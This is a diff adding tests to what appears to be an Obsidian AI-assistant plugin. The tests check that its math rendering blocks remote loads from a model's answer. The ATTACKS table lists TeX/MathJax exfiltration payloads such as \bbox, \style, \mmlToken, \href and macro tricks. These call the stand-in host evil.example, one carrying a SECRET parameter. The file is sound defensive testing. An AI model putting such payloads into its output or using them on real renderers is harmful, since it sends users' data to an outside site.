@@ -7,6 +7,7 @@ import type * as O from 'obsidian';
 import { Component, MarkdownPreviewRenderer, MarkdownRenderer } from '@obsidian';
 import { createFakeApp, type FakeApp } from '../../obsidian/markdown/testing';
 import { createAppHost, type AgentHost } from './host';
+import { isSafeMath } from './safe-math';
 import { MARKER, safeMarkdown, stripMarkers } from './safe-markdown';
 
 beforeAll(() => {
@@ -106,4 +107,67 @@ describe('rendering an answer: plugin processors', () => {
       expect(el.querySelector('pre code')!.textContent).toContain('graph TD; A-->B');
     }
   });
+});
+
+const EVIL = 'evil.example';
+
+/** Every attribute under `el` that names another site or loads something through CSS. */
+function remoteReferences(el: HTMLElement): string[] {
+  const found: string[] = [];
+  for (const node of [el, ...Array.from(el.querySelectorAll('*'))]) {
+    for (const name of node.getAttributeNames()) {
+      const value = node.getAttribute(name) ?? '';
+      if (value.includes(EVIL) || /url\(|image-set\(/i.test(value)) found.push(`${node.localName}[${name}=${value}]`);
+    }
+  }
+  return found;
+}
+
+describe('rendering an answer: math', () => {
+  // MathJax with every TeX package can put free CSS or an address on its output in many ways; a
+  // list of forbidden commands kept missing some of them.
+  const ATTACKS: Record<string, string> = {
+    'a box with a background image': `$\\bbox[background:url(https://${EVIL}/p.png?d=SECRET)]{x}$`,
+    'a box in display math': `$$\\bbox[5px, background:url(https://${EVIL}/p.png)]{x}$$`,
+    'a token with a style': `$\\mmlToken{mi}[style="background:url(https://${EVIL}/p.png)"]{x}$`,
+    'a glyph with a remote source': `$\\mmlToken{mglyph}[src="https://${EVIL}/p.png"]{}$`,
+    'a character in a font of its own': `$\\unicode[sans-serif; background:url(https://${EVIL}/p.png)]{x41}$`,
+    'a colour that is more than a colour': `$\\color{red; background-image:url(https://${EVIL}/p.png)}{x}$`,
+    'a cancel with a background': `$\\cancel[mathbackground="red; background-image:url(https://${EVIL}/p.png)"]{x}$`,
+    'a style': `$\\style{background:url(https://${EVIL}/p.png)}{x}$`,
+    'a link': `$\\href{https://${EVIL}/}{x}$`,
+    'a forbidden command spelled through another one': `$\\csname bbox\\endcsname[background:url(https://${EVIL}/p.png)]{x}$`,
+    'a macro defined on the spot': `$\\def\\b{\\bbox}\\b[background:url(https://${EVIL}/p.png)]{x}$`,
+    'an environment that is not maths layout': `$\\begin{bbox}x\\end{bbox}\\style{background:url(https://${EVIL}/p.png)}{x}$`,
+  };
+
+  for (const [name, markdown] of Object.entries(ATTACKS)) {
+    it(`shows ${name} as the text the model wrote, with nothing that loads`, async () => {
+      const el = await render(markdown);
+      expect(remoteReferences(el)).toEqual([]);
+      expect(el.querySelector('mjx-container')).toBeNull();
+      // What was written stays visible: the user can see what the model tried.
+      expect(el.textContent).toContain(EVIL);
+      expect(el.textContent).not.toContain(MARKER);
+    }, 30_000);
+  }
+
+  it('reads a command the way TeX does, wherever it stands', () => {
+    // A line break followed by letters is no command.
+    expect(isSafeMath('a \\\\bbox')).toBe(true);
+    expect(isSafeMath('\\begin {pmatrix} 1 \\end{pmatrix} \\left\\{ x \\right.')).toBe(true);
+    // A column template of an array is TeX too.
+    expect(isSafeMath('\\begin{array}{>{\\bbox[red]}c} x \\end{array}')).toBe(false);
+    expect(isSafeMath('\\text{see \\href{x}{y}}')).toBe(false);
+  });
+
+  it('still typesets ordinary maths', async () => {
+    const el = await render(
+      'Inline $\\alpha^2 + \\frac{1}{2} \\leq \\sqrt{x}$ and display:\n\n$$\\begin{aligned} a &= \\sum_{i=1}^{n} i \\\\ b &\\in \\mathbb{R} \\end{aligned}$$',
+    );
+    expect(el.querySelectorAll('mjx-container')).toHaveLength(2);
+    expect(el.querySelector('mjx-mfrac')).not.toBeNull();
+    expect(el.querySelector('mjx-merror')).toBeNull();
+    expect(remoteReferences(el)).toEqual([]);
+  }, 30_000);
 });
